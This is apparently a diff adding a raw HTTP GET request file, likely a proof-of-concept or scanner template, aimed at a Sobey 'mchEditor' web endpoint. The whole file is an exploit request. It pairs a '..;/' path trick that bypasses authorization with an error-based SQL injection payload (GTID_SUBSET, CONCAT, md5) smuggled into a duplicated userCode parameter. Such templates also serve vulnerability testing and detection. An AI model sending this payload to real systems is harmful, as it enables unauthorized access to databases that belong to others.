@@ -1,0 +1,5 @@
+GET /sobey-mchEditor/js/..;/mch/Jzt/statistics/countJztArticle?siteCode=&token=&userCode=admin&channelId=1&isRenYuan=1&userCode=1'+AND+GTID_SUBSET(CONCAT(0x7e,(SELECT+(ELT(1709=1709,1))),md5(1)),1709)and+'1'='1 HTTP/1.1
+Host: 
+Accept-Encoding: gzip
+Connection: keep-alive
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/[REDACTED] Safari/537.36
